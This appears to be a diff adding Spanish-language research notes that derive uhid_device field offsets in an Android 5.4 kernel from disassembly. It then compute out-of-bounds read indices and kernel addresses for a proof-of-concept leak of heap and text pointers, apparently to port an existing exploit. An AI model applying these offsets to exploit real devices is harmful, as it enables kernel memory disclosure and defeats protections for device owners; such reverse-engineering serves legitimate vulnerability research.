@@ -1,0 +1,53 @@
+# Offset de uhid_device->worker en kernel 5.4.289-qgki (2026-12-19)
+
+Metodo: desensamblado de kernel/kernel.elf con llvm-objdump del NDK r30 + contraste
+con drivers/hid/uhid.c v5.4 (guardado en notes/uhid_5.4.c).
+
+## Evidencia directa (no calculo manual)
+uhid_char_open @ ffffffc010e92288:
+  ffffffc010e922a4: mov w0, #0x2410        -> kmalloc_order_trace(size=9232, gfp=0xdc0, order=2)
+  ffffffc010e922cc: bl __mutex_init         -> devlock @ uhid+0x0000
+  ffffffc010e922d0: mov w8, #0x1280         -> report_lock @ uhid+0x1280 (4736)
+  ffffffc010e922ec: mov w8, #0x1160         -> waitq @ uhid+0x1160 (4448)
+  ffffffc010e92308: bl __init_waitqueue_head
+  ffffffc010e92310: mov w8, #0x12a0         -> report_wait @ uhid+0x12a0 (4768)
+  ffffffc010e92304: str wzr, [x21, #0x1178] -> qlock @ uhid+0x1178 (4472)
+  ffffffc010e92328: mov x8, #0xfffffffe0    -> work_struct.pending @ uhid+0x23e0
+  ffffffc010e9232c: mov w9, #0x23e8         -> work_struct.entry @ uhid+0x23e8
+  ffffffc010e92334: add x10, x10, #0xc94    -> x10 = ffffffc0117c3c94 (CFI thunk)
+  ffffffc010e9234c: str x8, [x21, #0x23e8]  -> entry.next
+  ffffffc010e92350: str x8, [x21, #0x23f0]  -> entry.prev
+  ffffffc010e92354: str x10, [x21, #0x23f8] -> worker.func = CFI thunk
+
+uhid_dev_create2 @ ffffffc010e9277c:
+  ffffffc010e9289c: adrp x8, 0xffffffc012c6f000
+  ffffffc010e928a0: ldr x1, [x8, #0xa30]    -> direccion de uhid_device_add_worker (GOT/reloc)
+  ffffffc010e928a4: mov w8, #0x23e0         -> &uhid->worker
+  ffffffc010e928ac: bl queue_work_on
+
+uhid_char_write @ ffffffc010e91eb0:
+  ffffffc010e91f0c: uhid_event_from_user(..., dest = uhid+0x40)  -> input_buf @ uhid+0x40 (64)
+  ffffffc010e920d8: ldrh w8, [uhid, #0x44]  -> input2.size @ uhid+0x44 (68)
+  ffffffc010e920e0: add x2, uhid, #0x46     -> input2.data @ uhid+0x46 (70)
+  ffffffc010e920f8: bl hid_input_report(hid, type, data=uhid+0x46, size)
+
+## Offsets resultantes
+  waitq            = uhid + 0x1160 (4448)
+  waitq.head.next  = uhid + 0x1168 (4456)   [low] / +0x116c (4460) [high]
+  qlock            = uhid + 0x1178 (4472)
+  head/tail        = uhid + 0x117c (4476)
+  worker           = uhid + 0x23e0 (9184)
+  worker.func      = uhid + 0x23f8 (9208)   [low] / +0x23fc (9212) [high]
+  valor almacenado en worker.func: ffffffc0117c3c94 (thunk CFI), NO ffffffc010e928cc
+  tamano struct    = 0x2410 (9232), alloc order-2 (16 KB)
+
+## Indices del PoC (formula: addr = uhid + 72 + 4*idx)
+  IDX_HEAP_LO = (4456-72)/4 = 1096  (igual que en 6.12)
+  IDX_HEAP_HI = (4460-72)/4 = 1097  (igual que en 6.12)
+  IDX_TEXT_LO = (9208-72)/4 = 2284  (antes 2288)
+  IDX_TEXT_HI = (9212-72)/4 = 2285  (antes 2289)
+  Nota: en 6.12 la base era uhid+88 porque input2.data estaba @86; aqui es uhid+72 (input2.data @70).
+
+## LINKED
+  LINKED_UHID_ADD_WORKER = 0xffffffc010e928cc (funcion real, segun instruccion)
+  LINKED_WORKER_FUNC_CFI = 0xffffffc0117c3c94 (valor realmente leido por el OOB)
